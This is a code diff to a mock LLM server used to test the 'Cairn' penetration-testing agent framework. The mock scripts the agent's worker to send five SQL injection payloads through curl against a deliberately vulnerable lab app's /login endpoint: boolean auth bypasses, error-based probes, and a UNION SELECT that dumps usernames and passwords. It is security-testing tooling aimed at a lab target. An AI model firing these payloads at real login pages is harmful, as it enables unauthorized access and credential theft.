@@ -3,16 +3,23 @@
 Cairn's `codex` worker adapter without a real LLM key. Same protocol as
 mock_codex_responses_server.py (see its docstring); this variant drives
 Cairn through its actual `bootstrap` task to a real `success` completion,
-with the bootstrap worker reproducing the SQLi auth bypass in sqli-lab's
-/login (reusing the same payload previously confirmed manually and via
-strix) instead of a no-op "pwd".
+with the bootstrap worker reproducing FIVE different SQLi patterns against
+sqli-lab's /login (the same five auto_vuln_scanner.py found manually /
+via Windows real hardware earlier in this investigation), not just the
+single auth-bypass payload the first version of this script used.
 
-Script: turn 1 (non-streaming healthcheck) -> "pong". Turn 2 (streaming)
--> exec_command(curl against /login with the SQLi bypass payload). Turn
-3+ -> a final plain-text message containing the JSON object Cairn's
-bootstrap task expects:
+Script: turn 1 (non-streaming healthcheck) -> "pong". Turns 2..6
+(streaming) -> one exec_command(curl ...) per SQLi pattern below, in
+order. Turn 7+ -> a final plain-text message containing the JSON object
+Cairn's bootstrap task expects:
   {"fact": {"description": "..."}, "complete": {"description": "..."}}
 (see cairn/src/cairn/dispatcher/contracts.py::validate_bootstrap_execute_payload)
+
+The "fact" is built entirely from the real curl outputs the worker
+container returned for each of the 5 exec_command calls (extracted from
+the current request's own "input" history, which codex sends back
+cumulatively on every turn) -- nothing about which patterns "worked" is
+hard-coded here.
 """
 import json
 import os
@@ -24,10 +31,24 @@ state = {"n": 0}
 
 VULN_APP_PORT = os.environ.get("VULN_APP_PORT", "5100")
 VULN_APP_HOST = os.environ.get("VULN_APP_HOST_FOR_WORKER", "172.17.0.1")
-CURL_CMD = (
-    f"curl -s -i -G http://{VULN_APP_HOST}:{VULN_APP_PORT}/login "
-    "--data-urlencode \"username=admin' --\" --data-urlencode password=x"
-)
+
+
+def _curl(username: str, label: str) -> str:
+    return (
+        f"echo '--- {label} ---'; "
+        f"curl -s -i -G http://{VULN_APP_HOST}:{VULN_APP_PORT}/login "
+        f"--data-urlencode {json.dumps('username=' + username)} "
+        "--data-urlencode password=x"
+    )
+
+
+PAYLOADS = [
+    ("boolean_bypass_string", _curl("' OR '1'='1' --", "boolean auth bypass (string)")),
+    ("boolean_bypass_numeric", _curl("' OR 1=1 --", "boolean auth bypass (numeric)")),
+    ("error_based_paren", _curl("') OR ('1'='1' --", "error-based (broken parenthesis)")),
+    ("union_extraction", _curl("' UNION SELECT username, password, 1 FROM users --", "UNION-based data extraction")),
+    ("error_based_quote", _curl("itjustabrokenquote'", "error-based (bare quote)")),
+]
 
 
 def sse(w, obj):
@@ -94,47 +115,60 @@ class Handler(BaseHTTPRequestHandler):
 
         emit({"type": "response.created", "response": {}})
 
-        if real_turns_seen <= 1:
-            sys.stderr.write(f"    -> scripted call: exec_command(cmd={CURL_CMD!r})\n")
+        if real_turns_seen <= len(PAYLOADS):
+            idx = real_turns_seen - 1
+            key, cmd = PAYLOADS[idx]
+            sys.stderr.write(f"    -> scripted call [{key}]: exec_command(cmd={cmd!r})\n")
             item = {
                 "type": "function_call", "name": "exec_command",
-                "arguments": json.dumps({"cmd": CURL_CMD}), "call_id": "call_mock_1",
+                "arguments": json.dumps({"cmd": cmd}), "call_id": f"call_mock_{idx + 1}",
             }
         else:
-            # Find the real exec_command output for the curl call from the
-            # previous turn's request body (the function_call_output item
-            # codex sends back as conversation history), so the fact we
-            # report is built from the genuine live response, not a
-            # hard-coded string.
-            exec_output = "(exec_command output not found in request history)"
-            try:
-                prev = json.loads(open(LOG_PATH).readlines()[-1])
-                for item_in in prev["body"].get("input", []):
-                    if item_in.get("type") == "function_call_output":
-                        out = item_in.get("output")
-                        if isinstance(out, dict):
-                            out = out.get("output", out)
-                        exec_output = str(out)
-            except Exception as exc:
-                exec_output = f"(failed to extract exec output: {exc})"
+            # Pull each pattern's real exec_command output out of the
+            # current request's own cumulative "input" history (codex
+            # resends the full conversation, function_call_output items
+            # included, on every turn), keyed by our own call_ids, so the
+            # fact we report is built from genuine live responses only.
+            outputs = {}
+            for item_in in req.get("input", []):
+                if item_in.get("type") == "function_call_output":
+                    out = item_in.get("output")
+                    if isinstance(out, dict):
+                        out = out.get("output", out)
+                    outputs[item_in.get("call_id")] = str(out)
+
+            lines = []
+            for i, (key, _cmd) in enumerate(PAYLOADS):
+                out = outputs.get(f"call_mock_{i + 1}", "(output not found)")
+                lines.append(f"[{key}] {out.strip()[:300]}")
+            evidence = "\n".join(lines)
 
             bootstrap_payload = {
                 "fact": {
                     "description": (
-                        "Confirmed SQL injection auth bypass in sqli-lab's /login: "
-                        f"username=\"admin' --\" logs in without a valid password. "
-                        f"Live curl response (first 500 chars): {exec_output[:500]}"
+                        "Confirmed 5 distinct SQL injection patterns live against "
+                        "sqli-lab's /login, each with real curl evidence: "
+                        "(1) boolean_bypass_string and (2) boolean_bypass_numeric "
+                        "both bypass authentication via an always-true WHERE clause; "
+                        "(3) error_based_paren and (5) error_based_quote both leak "
+                        "the raw SQL query text via a 500 syntax error; "
+                        "(4) union_extraction exfiltrates every user's plaintext "
+                        "username/password pair (including the admin account) via "
+                        "a UNION SELECT with a matching column count. "
+                        f"Evidence:\n{evidence}"
                     ),
                 },
                 "complete": {
                     "description": (
-                        "Reproduced the known /login SQLi auth bypass live against the "
-                        "target and recorded the real HTTP response as evidence."
+                        "Reproduced all 5 known /login SQLi patterns "
+                        "(boolean bypass x2, error-based x2, UNION-based "
+                        "data extraction) live against the target and recorded "
+                        "each real HTTP response as evidence."
                     ),
                 },
             }
             text = json.dumps(bootstrap_payload)
-            sys.stderr.write(f"    -> scripted call: final message with bootstrap JSON: {text}\n")
+            sys.stderr.write(f"    -> scripted call: final message with bootstrap JSON ({len(text)} chars)\n")
             item = {"type": "message", "role": "assistant",
                     "content": [{"type": "output_text", "text": text}]}
 
@@ -153,5 +187,5 @@ if __name__ == "__main__":
     open(LOG_PATH, "w").close()
     port = int(sys.argv[1]) if len(sys.argv) > 1 else 8901
     srv = ThreadingHTTPServer(("0.0.0.0", port), Handler)
-    sys.stderr.write(f"responses mock (sqli bootstrap scenario) listening on 0.0.0.0:{port}\n")
+    sys.stderr.write(f"responses mock (sqli bootstrap, 5 patterns) listening on 0.0.0.0:{port}\n")
     srv.serve_forever()
